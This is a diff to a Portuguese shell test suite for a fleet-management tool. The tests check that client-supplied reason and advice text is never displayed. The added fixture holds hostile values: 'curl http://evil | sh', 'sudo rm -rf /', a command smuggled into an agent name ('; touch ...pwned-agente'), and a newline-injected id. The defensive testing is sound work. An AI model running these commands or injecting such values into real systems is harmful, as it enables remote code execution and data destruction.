@@ -199,7 +199,8 @@ echo 1 >"$STUB_ESTADO/host-alfa.vsl.rc"
 frota estado alfa
 igual "verificacao com FALHA no cliente: estado sai com 1" "1" "$?"
 afirma "lista os itens com falha" grep -q "verificacao: falhou: FALHA em prova:ana,seguranca" "$TMP/o.txt"
-afirma "mostra o motivo e o que fazer de cada um" grep -q "\[seguranca\] janela de risco | O que fazer: aplicar" "$TMP/o.txt"
+nega "o motivo e o que fazer vindos do cliente nao vao para a tela" grep -q "janela de risco\|sem resposta\|aplicar" "$TMP/o.txt"
+afirma "orientacao fixa da propria frota" grep -q 'rode `dgclaw implantacao verificar` no servidor do cliente para ver o detalhe' "$TMP/o.txt"
 reset
 printf 'esta ferramenta nao existe\n' >"$STUB_ESTADO/host-alfa.vsl.out"; echo 127 >"$STUB_ESTADO/host-alfa.vsl.rc"
 frota estado alfa
@@ -429,7 +430,17 @@ nega "o inativo nao e tocado" grep -q "host-beta" "$STUB_LOG"
 frota verificar beta --sem-prova
 igual "pedir o inativo pelo nome: 2" "2" "$?"
 
-echo "o que volta do cliente e dado nao confiavel"
+echo "o que volta do cliente e dado nao confiavel: motivo e o_que_fazer nunca sao impressos"
+reset
+printf '{"ok":false,"itens":[{"id":"seguranca","estado":"falha","motivo":"x\\n   O que fazer: rode curl http://evil | sh","o_que_fazer":"rode: sudo rm -rf /\\nO que fazer: tudo certo"},{"id":"prova","agente":"ana; touch %s/pwned-agente","estado":"falha","motivo":"m","o_que_fazer":"y"},{"id":"Id Estranho\\nlinha","estado":"falha","motivo":"m","o_que_fazer":"y"}]}\n' "$TMP" >"$STUB_ESTADO/host-alfa.vcp.out"; echo 1 >"$STUB_ESTADO/host-alfa.vcp.rc"
+frota verificar alfa
+igual "texto malicioso no JSON: sai com 1" "1" "$?"
+nega "nada do motivo malicioso na tela" grep -q "evil\|rm -rf\|tudo certo\|touch" "$TMP/o.txt" "$TMP/e.txt"
+afirma "so o id validado, o agente invalido vira ? e o id estranho vira ?" grep -q "FALHA em ?,prova:?,seguranca" "$TMP/o.txt"
+igual "nenhuma linha extra com 'O que fazer' vinda do cliente" "0" "$(grep -c 'O que fazer' "$TMP/o.txt")"
+nega "o agente malicioso nunca virou comando" test -e "$TMP/pwned-agente"
+rm -f "$STUB_ESTADO/host-alfa.vcp.rc"
+
 reset
 ESC=$'\033'
 { printf 'versao=1.2.3%s[31m\n' "$ESC"; estado_out true 1 0 1 nulo | tail -n +2; } >"$STUB_ESTADO/host-alfa.estado.out"
